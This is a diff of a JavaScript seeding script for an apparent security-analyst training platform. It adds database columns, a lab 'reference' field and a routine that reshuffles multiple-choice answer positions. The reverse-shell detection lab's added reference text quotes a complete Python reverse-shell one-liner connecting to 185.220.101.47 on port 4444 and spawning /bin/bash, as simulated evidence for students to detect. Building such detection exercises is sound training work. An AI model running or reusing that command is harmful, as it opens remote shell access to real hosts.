@@ -36,10 +36,13 @@ db.exec(fs.readFileSync(SCHEMA_PATH, 'utf8'));
 const migrations = [
   [`ALTER TABLE labs ADD COLUMN is_visible INTEGER DEFAULT 1`,             'labs.is_visible'],
   [`ALTER TABLE labs ADD COLUMN evidence TEXT`,                             'labs.evidence'],
+  [`ALTER TABLE labs ADD COLUMN reference TEXT`,                            'labs.reference'],
   [`ALTER TABLE labs ADD COLUMN lab_id TEXT`,                              'labs.lab_id'],
   [`ALTER TABLE labs ADD COLUMN session_tag TEXT`,                         'labs.session_tag'],
   [`ALTER TABLE labs ADD COLUMN evidence_files TEXT`,                      'labs.evidence_files'],
   [`ALTER TABLE labs ADD COLUMN tools TEXT`,                               'labs.tools'],
+  [`ALTER TABLE labs ADD COLUMN is_exam INTEGER DEFAULT 0`,                 'labs.is_exam'],
+  [`ALTER TABLE capstone_submissions ADD COLUMN ir_score INTEGER DEFAULT NULL`, 'capstone_submissions.ir_score'],
   [`ALTER TABLE questions ADD COLUMN alert_ref TEXT`,                      'questions.alert_ref'],
   [`ALTER TABLE questions ADD COLUMN hint_levels TEXT`,                    'questions.hint_levels'],
   [`ALTER TABLE user_answers ADD COLUMN hints_used INTEGER DEFAULT 0`,     'user_answers.hints_used'],
@@ -5664,7 +5667,7 @@ const labs = [
   {"slug":"s2-d2-l7-netstat-analysis","title":"Netstat Analysis — Identifying the Attacker C2 Session","lab_id": "S2-D2-L6","session_tag": null,"description":"Analyse netstat -ano output from a compromised Windows host. Identify the attacker C2 connection by correlating the foreign IP, port, and PID to a suspicious process.","difficulty":"beginner","category":"Windows Security","points":100,"alert_refs":"[]","order_index":74,"is_visible":1},
   {"slug":"s2-d2-l8-powershell-analyst-challenge","title":"PowerShell Analyst Challenge — Suspicious Process Identification","lab_id": "S2-D2-L7","session_tag": null,"description":"Analyse Get-Process output from a Windows host. Identify the suspicious process based on name anomaly, file path, CPU usage, and parent process indicators.","difficulty":"beginner","category":"Windows Security","points":100,"alert_refs":"[]","order_index":75,"is_visible":1},
   {"slug":"s2-d3-l1-linux-filesystem-forensics","title":"Linux Filesystem Forensics — Suspicious /tmp Artefacts","lab_id": "S2-D3-L2","session_tag": null,"description":"Examine ls -la output from a suspicious /tmp directory. Identify attacker-planted artefacts based on filename patterns, permissions, file size, and modification time.","difficulty":"beginner","category":"Linux Security","points":100,"alert_refs":"[]","order_index":76,"is_visible":1},
-  {"slug":"s2-d3-l3-linux-process-tree","title":"Linux Process Tree — Reverse Shell Detection","lab_id": "S2-D3-L4","session_tag": null,"description":"Analyse ps aux output from a web server. Identify the anomalous reverse shell process based on command line, parent process, and running user.","difficulty":"beginner","category":"Linux Security","points":100,"alert_refs":"[]","order_index":77,"is_visible":1},
+  {"slug":"s2-d3-l3-linux-process-tree","title":"Linux Process Tree — Reverse Shell Detection","lab_id": "S2-D3-L4","session_tag": null,"description":"Analyse ps aux output from a web server. Identify the anomalous reverse shell process based on command line, parent process, and running user.","difficulty":"beginner","category":"Linux Security","points":100,"alert_refs":"[]","order_index":77,"is_visible":1,"reference":"S2-D3-L4-A01 Process Snapshot — WEB-SRV-03\n\nps aux --forest excerpt:\nwww-data 1842  0.0  0.3  20492  8208 ?        S    09:14   0:00 nginx: worker process\nwww-data 2197  0.1  0.2  14672  6120 ?        S    09:16   0:00  \\_ /bin/sh -c python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"185.220.101.47\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn(\"/bin/bash\")'\nwww-data 2198  0.0  0.4  31744 10488 ?        S    09:16   0:00      \\_ python3 -c import socket,os,pty; s.connect((\"185.220.101.47\",4444)); pty.spawn(\"/bin/bash\")\n\nnetstat -antp excerpt:\ntcp 0 0 10.10.30.23:52844 185.220.101.47:4444 ESTABLISHED 2198/python3\n\nKey context: the suspicious child process runs as www-data under the nginx worker and opens an outbound reverse shell to 185.220.101.47 on TCP/4444."},
   {"slug":"s2-d3-l4-b-linux-log-anatomy","title":"Linux Log Anatomy — Multi-Source Field Extraction","lab_id": "S2-D3-L5","session_tag": null,"description":"Extract timestamp, source IP, and event type from 10 log lines drawn from auth.log, syslog, kern.log, apache2/access.log, and Wazuh JSON. Learn each format and identify analyst-relevant fields.","difficulty":"beginner","category":"Linux Security","points":100,"alert_refs":"[]","order_index":78,"is_visible":1},
   {"slug":"s2-d3-l5-linux-command-challenge","title":"Linux Command Challenge — grep, awk, sort, uniq Pipelines","lab_id": "S2-D3-L7","session_tag": null,"description":"Select the correct bash command or pipeline for 15 analyst tasks. Each task has 4 options — select the one that correctly solves the problem.","difficulty":"beginner","category":"Linux Security","points":100,"alert_refs":"[]","order_index":79,"is_visible":1},
   {"slug":"s2-d4-l1-aws-service-identification","title":"AWS Service Identification — CloudTrail EventSource Mapping","lab_id": "S2-D4-L1","session_tag": null,"description":"Given a CloudTrail eventSource field, identify the AWS service, describe what it does, and explain the security risk if an attacker gains access to it.","difficulty":"beginner","category":"Cloud Security","points":100,"alert_refs":"[]","order_index":80,"is_visible":1},
@@ -5727,6 +5730,11 @@ db.prepare(`CREATE TABLE IF NOT EXISTS labs (
   category TEXT,
   points INTEGER DEFAULT 100,
   alert_refs TEXT DEFAULT '[]',
+  evidence TEXT,
+  reference TEXT,
+  evidence_files TEXT,
+  tools TEXT,
+  is_exam INTEGER DEFAULT 0,
   order_index INTEGER DEFAULT 0
 )`).run();
 
@@ -5737,16 +5745,18 @@ try { db.prepare('ALTER TABLE labs ADD COLUMN is_visible INTEGER DEFAULT 1').run
 try { db.prepare('ALTER TABLE labs ADD COLUMN lab_id TEXT').run(); } catch(e) {}
 try { db.prepare('ALTER TABLE labs ADD COLUMN session_tag TEXT').run(); } catch(e) {}
 try { db.prepare('ALTER TABLE labs ADD COLUMN tags TEXT DEFAULT "[]"').run(); } catch(e) {}
+try { db.prepare('ALTER TABLE labs ADD COLUMN is_exam INTEGER DEFAULT 0').run(); } catch(e) {}
 
 const insertLab = db.prepare(`
-  INSERT OR REPLACE INTO labs (slug,title,lab_id,session_tag,description,difficulty,category,points,alert_refs,order_index,is_visible,evidence_files,tools)
-  VALUES (?,?,?,?,?,?,?,?,?,?,?,?,?)`);
+  INSERT OR REPLACE INTO labs (slug,title,lab_id,session_tag,description,difficulty,category,points,alert_refs,order_index,is_visible,evidence,reference,evidence_files,tools,is_exam)
+  VALUES (?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?)`);
 applyCurriculumMetadataToLabs(labs);
 for (const l of labs) {
   const ef = l.evidence_files ? JSON.stringify(l.evidence_files) : null;
   const tl = l.tools ? JSON.stringify(l.tools) : null;
   insertLab.run(l.slug, l.title, l.lab_id || null, l.session_tag || null, l.description, l.difficulty, l.category, l.points,
-                l.alert_refs || '[]', l.order_index, l.is_visible != null ? l.is_visible : 1, ef, tl);
+                l.alert_refs || '[]', l.order_index, l.is_visible != null ? l.is_visible : 1,
+                l.evidence || null, l.reference || null, ef, tl, l.is_exam ? 1 : 0);
 }
 console.log(`✓ ${labs.length} labs seeded`);
 // ── Tag new labs ─────────────────────────────────────────────────────────
@@ -7812,8 +7822,66 @@ const insertQ = db.prepare(`
   (lab_id,order_index,points,difficulty,answer_type,question,options,correct_answer,hint,hint_levels,explanation)
   VALUES (?,?,?,?,?,?,?,?,?,?,?)`);
 
+function parseChoiceOptions(value) {
+  if (!value) return [];
+  if (Array.isArray(value)) return value.map(opt => String(opt));
+  try {
+    const parsed = JSON.parse(value);
+    return Array.isArray(parsed) ? parsed.map(opt => String(opt)) : [];
+  } catch {
+    return [];
+  }
+}
+
+function stripChoiceLabel(value) {
+  return String(value || '').trim().replace(/^[A-Z](?:\)|\.|:|\s+-\s+|\s+--?\s+)/i, '').trim();
+}
+
+function explicitChoiceLetter(value) {
+  const text = String(value || '').trim();
+  if (/^[a-d]$/i.test(text)) return text.toUpperCase();
+  const labelled = text.match(/^([a-d])(?:\)|\.|:|\s+-\s+|\s+--?\s+)/i);
+  return labelled ? labelled[1].toUpperCase() : null;
+}
+
+function normalizedChoiceText(value) {
+  return stripChoiceLabel(value).toLowerCase().replace(/\s+/g, ' ');
+}
+
+function deterministicChoiceOffset(slug) {
+  return String(slug || '').split('').reduce((sum, ch) => sum + ch.charCodeAt(0), 0);
+}
+
+function rebalanceChoiceQuestion(q) {
+  if (q.answer_type !== 'choice') return q;
+  const options = parseChoiceOptions(q.options);
+  if (options.length < 2 || options.length > 4) return q;
+
+  const letter = explicitChoiceLetter(q.correct_answer);
+  let correctIdx = letter ? letter.charCodeAt(0) - 65 : -1;
+  if (correctIdx < 0 || correctIdx >= options.length) {
+    const wanted = normalizedChoiceText(q.correct_answer);
+    correctIdx = options.findIndex(opt => normalizedChoiceText(opt) === wanted);
+  }
+  if (correctIdx < 0 || correctIdx >= options.length) return q;
+
+  const targetIdx = (deterministicChoiceOffset(q.lab_slug) + Number(q.order_index || 0) - 1) % options.length;
+  const plainOptions = options.map(stripChoiceLabel);
+  const correctText = plainOptions[correctIdx];
+  const remaining = plainOptions.filter((_, idx) => idx !== correctIdx);
+  const arranged = [];
+  for (let idx = 0; idx < options.length; idx++) {
+    arranged[idx] = idx === targetIdx ? correctText : remaining.shift();
+  }
+  const labelled = arranged.map((text, idx) => `${String.fromCharCode(65 + idx)}) ${text}`);
+  q.options = JSON.stringify(labelled);
+  q.correct_answer = labelled[targetIdx];
+  return q;
+}
+
 let qCount = 0;
 for (const q of questions) {
+  rebalanceChoiceQuestion(q);
   const labId = labMap[q.lab_slug];
   if (!labId) { console.warn('Unknown lab slug:', q.lab_slug); continue; }
   const derivedHintLevels = Array.isArray(q.hint_levels) && q.hint_levels.length
@@ -7892,6 +7960,7 @@ const newLabQuestions = [
 ];
 
 for (const q of newLabQuestions) {
+  rebalanceChoiceQuestion(q);
   const lab = db.prepare(`SELECT id FROM labs WHERE slug=?`).get(q.lab_slug);
   if (!lab) { console.warn(`[questions] Lab not found: ${q.lab_slug}`); continue; }
   db.prepare(`INSERT OR REPLACE INTO questions
